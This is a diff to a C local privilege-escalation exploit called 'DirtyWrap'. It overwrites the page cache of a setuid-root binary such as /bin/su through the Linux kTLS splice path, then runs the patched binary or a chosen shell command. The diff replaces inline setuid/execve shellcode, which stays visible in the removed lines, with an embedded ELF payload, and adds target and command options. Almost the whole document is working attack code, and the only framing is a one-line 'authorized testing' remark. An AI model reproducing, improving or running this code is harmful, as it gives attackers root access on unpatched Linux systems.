@@ -3,8 +3,17 @@
  *
  * Dirty Wrap - C port of DirtyWrap.py.
  *
- * Page-cache overwrite primitive for the Linux kTLS send path. For authorized
- * testing only.
+ * Page-cache overwrite primitive for the Linux kTLS send path. The target is
+ * the leading part of any readable setuid-root file, replaced in page cache
+ * with a complete freestanding ELF payload embedded at link time. This avoids
+ * assumptions about the target's ELF layout or entry point.
+ *
+ * Usage: DirtyWrap [target] [command]
+ *   target   default: /bin/su
+ *   command  optional shell command to run after patching; when omitted the
+ *            target itself is executed directly.
+ *
+ * For authorized testing only.
  */
 
 #define _GNU_SOURCE
@@ -22,6 +31,7 @@
 #include <stdlib.h>
 #include <string.h>
 #include <sys/socket.h>
+#include <sys/stat.h>
 #include <sys/types.h>
 #include <sys/uio.h>
 #include <unistd.h>
@@ -48,29 +58,16 @@
 #define SPLICE_F_MORE 4
 #endif
 
-#define TARGET "/bin/su"
-
-static const unsigned char payload[] = {
-    0x31, 0xff,             /* xor edi, edi */
-    0x6a, 0x69,             /* push 0x69 */
-    0x58,                   /* pop rax (__NR_setuid) */
-    0x0f, 0x05,             /* syscall */
-    0x31, 0xd2,             /* xor edx, edx */
-    0x52,                   /* push rdx */
-    0x48, 0xb8, 0x2f, 0x62, 0x69, 0x6e, 0x2f, 0x73, 0x68, 0x00,
-                            /* movabs rax, "/bin/sh\0" */
-    0x50,                   /* push rax */
-    0x48, 0x89, 0xe7,       /* mov rdi, rsp */
-    0x52,                   /* push rdx (argv NULL) */
-    0x57,                   /* push rdi (argv[0]) */
-    0x48, 0x89, 0xe6,       /* mov rsi, rsp */
-    0x6a, 0x3b,             /* push 0x3b */
-    0x58,                   /* pop rax (__NR_execve) */
-    0x0f, 0x05,             /* syscall */
-};
-
-#define PAYLOAD_LEN (sizeof(payload))
+#define DEFAULT_TARGET "/bin/su"
 #define PAGE_SIZE 4096
+#define DET_CHUNK_MAX 34
+#define RACE_CHUNK_MAX 15
+
+/* Symbols synthesized by `ld -r -b binary -o payload.o payload`. */
+extern const unsigned char _binary_payload_start[];
+extern const unsigned char _binary_payload_end[];
+#define PAYLOAD (_binary_payload_start)
+#define PAYLOAD_LEN ((size_t)(_binary_payload_end - _binary_payload_start))
 
 /* TLS 1.2, TLS_CIPHER_AES_GCM_128, all-zero iv/key/salt/seq. */
 static const unsigned char tls_crypto_info[40] = {
@@ -80,7 +77,7 @@ static const unsigned char tls_crypto_info[40] = {
 static const char fill_bytes[16] = "CCCCCCCCCCCCCCCC";
 
 static int g_sock = -1;
-static unsigned char g_race_payload[16];
+static unsigned char g_race_payload[RACE_CHUNK_MAX + 1];
 static size_t g_race_payload_len;
 static atomic_int g_race_step = 0;
 
@@ -91,6 +88,17 @@ static void die(const char *what)
 {
     fprintf(stderr, "DirtyWrap: %s: %s\n", what, strerror(errno));
     exit(EXIT_FAILURE);
+}
+
+static void usage(FILE *stream, const char *prog)
+{
+    fprintf(stream,
+            "usage: %s [target] [command]\n"
+            "  target   readable setuid-root file to patch in page cache"
+            " (default: " DEFAULT_TARGET ")\n"
+            "  command  optional shell command to run after patching;"
+            " if omitted, target is exec'd directly\n",
+            prog);
 }
 
 static int send_all(int fd, const void *buf, size_t len, int flags)
@@ -138,30 +146,32 @@ static void *race_sender(void *arg)
     return NULL;
 }
 
-static int first_wrong_byte(int target, off_t entry_off)
+static int first_wrong_byte(int target, off_t base_off,
+                            unsigned char *scratch)
 {
-    unsigned char cur[PAYLOAD_LEN];
-    ssize_t got = pread(target, cur, sizeof(cur), entry_off);
+    ssize_t got = pread(target, scratch, PAYLOAD_LEN, base_off);
 
     if (got < 0)
         die("pread target");
-    if ((size_t)got != sizeof(cur)) {
-        fprintf(stderr, "DirtyWrap: short read from " TARGET "\n");
+    if ((size_t)got != PAYLOAD_LEN) {
+        fprintf(stderr, "DirtyWrap: short read from target\n");
         exit(EXIT_FAILURE);
     }
 
     for (size_t i = 0; i < PAYLOAD_LEN; i++) {
-        if (cur[i] != payload[i])
+        if (scratch[i] != PAYLOAD[i])
             return (int)i;
     }
     return -1;
 }
 
-int main(void)
+int main(int argc, char **argv)
 {
+    const char *target_path = DEFAULT_TARGET;
+    const char *command = NULL;
     int target;
-    unsigned char elf_entry[8];
-    uint64_t entry_off = 0;
+    struct stat st;
+    unsigned char *scratch;
     int sock;
     int pipefd[2];
     int sp[2];
@@ -169,19 +179,62 @@ int main(void)
     socklen_t addr_len;
     struct iovec gadget_iov;
     pthread_t thread;
+    off_t base_off = 0;
+    int deterministic;
+    int pos;
+
+    if (argc > 1 && (!strcmp(argv[1], "-h") || !strcmp(argv[1], "--help"))) {
+        usage(stdout, argv[0]);
+        return 0;
+    }
+    if (argc > 3) {
+        usage(stderr, argv[0]);
+        return 2;
+    }
+    if (argc > 1)
+        target_path = argv[1];
+    if (argc > 2)
+        command = argv[2];
+
+    if (PAYLOAD_LEN == 0) {
+        fprintf(stderr, "DirtyWrap: embedded payload is empty\n");
+        return 1;
+    }
 
     signal(SIGPIPE, SIG_IGN);
 
-    target = open(TARGET, O_RDONLY);
+    target = open(target_path, O_RDONLY | O_CLOEXEC);
     if (target < 0)
-        die("open " TARGET);
+        die("open target");
 
-    if (pread(target, elf_entry, sizeof(elf_entry), 24) !=
-        (ssize_t)sizeof(elf_entry))
-        die("pread ELF entry");
+    if (fstat(target, &st) < 0)
+        die("fstat target");
+    if (!S_ISREG(st.st_mode)) {
+        fprintf(stderr, "DirtyWrap: %s is not a regular file\n", target_path);
+        return 1;
+    }
+    if (st.st_size < (off_t)PAYLOAD_LEN) {
+        fprintf(stderr,
+                "DirtyWrap: %s is only %lld bytes, smaller than the %zu-byte "
+                "payload; DirtyWrap cannot extend a file\n",
+                target_path, (long long)st.st_size, PAYLOAD_LEN);
+        return 1;
+    }
+    if (st.st_uid != 0 || !(st.st_mode & S_ISUID)) {
+        fprintf(stderr,
+                "[!] warning: %s is not setuid-root (uid=%u mode=%04o)\n",
+                target_path, (unsigned)st.st_uid,
+                (unsigned)(st.st_mode & 07777));
+    }
 
-    for (int i = 0; i < 8; i++)
-        entry_off |= (uint64_t)elf_entry[i] << (8 * i);
+    fprintf(stderr, "[+] target:  %s\n", target_path);
+    fprintf(stderr, "[+] payload: %zu bytes\n", PAYLOAD_LEN);
+    if (command)
+        fprintf(stderr, "[+] command: sh -c '%s'\n", command);
+
+    scratch = malloc(PAYLOAD_LEN);
+    if (!scratch)
+        die("malloc");
 
     sock = socket(AF_INET, SOCK_STREAM, 0);
     if (sock < 0)
@@ -228,36 +281,38 @@ int main(void)
     }
     pthread_detach(thread);
 
-    int deterministic = 1;
-    int pos = first_wrong_byte(target, (off_t)entry_off);
+    deterministic = 1;
+    pos = first_wrong_byte(target, base_off, scratch);
 
     while (pos >= 0) {
         size_t n = PAYLOAD_LEN - (size_t)pos;
         size_t page_left =
-            PAGE_SIZE - (size_t)((entry_off + (uint64_t)pos) % PAGE_SIZE);
+            PAGE_SIZE - (size_t)((base_off + (off_t)pos) % PAGE_SIZE);
 
+        if (deterministic && n > DET_CHUNK_MAX)
+            n = DET_CHUNK_MAX;
         if (n > page_left)
             n = page_left;
 
         if (deterministic) {
-            (void)lseek(target, (off_t)(entry_off + (uint64_t)pos), SEEK_SET);
+            (void)lseek(target, base_off + (off_t)pos, SEEK_SET);
             (void)splice(target, NULL, pipefd[1], NULL, n, 0);
             (void)splice(pipefd[0], NULL, sock, NULL, n, SPLICE_F_MORE);
             if (send_all(sp[0], fill_bytes, 16, 0) < 0)
                 die("send sp[0]");
             (void)splice(sp[1], NULL, pipefd[1], NULL, 16, 0);
             (void)splice(pipefd[0], NULL, sock, NULL, 16, SPLICE_F_MORE);
-            if (send_all(sock, payload + pos, n, MSG_MORE) < 0)
+            if (send_all(sock, PAYLOAD + pos, n, MSG_MORE) < 0)
                 die("send payload");
         } else {
             size_t filler;
 
-            if (n > 15)
-                n = 15;
+            if (n > RACE_CHUNK_MAX)
+                n = RACE_CHUNK_MAX;
             filler = 16 - n;
 
             g_race_payload[0] = 0x90;
-            memcpy(g_race_payload + 1, payload + pos, n);
+            memcpy(g_race_payload + 1, PAYLOAD + pos, n);
             g_race_payload_len = n + 1;
             atomic_store_explicit(&g_race_step, 1, memory_order_release);
 
@@ -267,7 +322,7 @@ int main(void)
 
             if (send_all(sp[0], fill_bytes, filler, 0) < 0)
                 die("send sp[0]");
-            (void)lseek(target, (off_t)(entry_off + (uint64_t)pos), SEEK_SET);
+            (void)lseek(target, base_off + (off_t)pos, SEEK_SET);
             (void)splice(target, NULL, pipefd[1], NULL, n, 0);
             (void)splice(sp[1], NULL, pipefd[1], NULL, filler, 0);
             (void)vmsplice(pipefd[1], &gadget_iov, 1, 0);
@@ -285,12 +340,19 @@ int main(void)
             die("flush record");
         (void)recv(sock, g_drain_buf, sizeof(g_drain_buf), MSG_DONTWAIT);
 
-        int next = first_wrong_byte(target, (off_t)entry_off);
+        int next = first_wrong_byte(target, base_off, scratch);
         if (deterministic && next == pos)
             deterministic = 0;
         pos = next;
     }
 
-    execl(TARGET, TARGET, (char *)NULL);
-    die("execl " TARGET);
+    free(scratch);
+
+    if (command) {
+        execl("/bin/sh", "sh", "-c", command, (char *)NULL);
+        die("execl /bin/sh");
+    }
+
+    execl(target_path, target_path, (char *)NULL);
+    die("execl target");
 }
